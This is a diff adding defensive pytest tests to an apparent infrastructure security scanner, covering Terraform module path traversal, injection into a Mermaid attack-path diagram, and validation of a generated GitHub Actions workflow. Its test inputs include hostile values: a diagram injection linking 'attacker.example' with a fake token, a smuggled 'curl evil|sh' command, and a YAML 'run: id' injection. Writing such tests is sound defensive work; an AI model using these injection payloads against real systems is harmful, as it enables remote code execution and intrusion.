@@ -139,4 +139,50 @@ def test_the_drill_stops_everything():
     result = drill.run()
     through = [c["id"] for c in result["cases"] if not c["skipped"] and not c["stopped"]]
     assert through == [], result
-    assert result["total"] == 20
+    assert result["total"] == 21
+
+
+def test_shared_local_modules_are_followed_and_kept_inside_the_repository(tmp_path):
+    (tmp_path / ".git").mkdir()
+    env, locker, role = tmp_path / "envs" / "prod", tmp_path / "modules" / "locker", tmp_path / "modules" / "role"
+    for d in (env, locker, role):
+        d.mkdir(parents=True)
+    (env / "main.tf").write_text('module "locker" {\n  source = "../../modules/locker"\n}\n', encoding="utf-8")
+    (locker / "main.tf").write_text('module "role" {\n  source = "../role"\n}\n', encoding="utf-8")
+    (role / "main.json.tf.json").write_text('{"module": {"inner": {"source": "./nested"}}}', encoding="utf-8")
+    assert gjallarhorn.find_root(env) == tmp_path
+    found, hits = gjallarhorn.local_modules([env], tmp_path)
+    assert found == [locker, role] and hits == []          # ./nested is missing: init's problem, not a copy
+    (role / "evil.tf").write_text('module "x" {\n  source = "../../../outside"\n}\n', encoding="utf-8")
+    _, hits = gjallarhorn.local_modules([env], tmp_path)
+    assert [(h.law, h.file) for h in hits] == [("GJ-08", "modules/role/evil.tf")]
+
+
+def test_the_attack_path_diagram_cannot_be_injected():
+    from bifrost import heimdall
+
+    hostile = 'x"]\nclick n0 "https://attacker.example" _blank\n```\n@octocat ghs_' + "a" * 36
+    diagram = heimdall.mermaid([{"entry": hostile, "start": "dev", "sink": "admin", "sink_title": "",
+                                 "hops": [{"to": hostile, "via": hostile}]}])
+    body = diagram.split("\n")[2:-1]
+    assert diagram.startswith("```mermaid\nflowchart LR\n") and diagram.count("```") == 2
+    assert all(line.startswith("  ") for line in body)                 # every line is ours, none started by input
+    assert '"' not in "".join(line.split('"')[1] for line in body if line.count('"') == 2 and "[" in line)
+    assert "@" not in diagram and "ghs_" not in diagram and "click" not in [w for line in body for w in line.split()[:1]]
+
+
+def test_init_writes_a_pinned_least_privilege_workflow(tmp_path, monkeypatch):
+    import pytest
+
+    from bifrost import init
+
+    sha = "e4ba4b1d62d1f0d49ba83eb464ec3c01a70798e0"
+    text = init.workflow(["terraform/prod", "terraform/shared"], sha, "5.0.0")
+    assert f"danielguillaumont/bifrost@{sha} # v5.0.0" in text and "path: terraform/prod terraform/shared" in text
+    assert "permissions: {}" in text and "persist-credentials: false" in text and "pull_request_target" not in text
+    for bad in ("v5.0.0", "e4ba4b1"):                        # tags and short SHAs can be moved or collide
+        with pytest.raises(ValueError):
+            init.workflow(["terraform"], bad, "5.0.0")
+    for bad in ("../outside", "x; curl evil|sh", "a\n  run: id"):  # the path lands in YAML
+        with pytest.raises(ValueError):
+            init.workflow([bad], sha, "5.0.0")
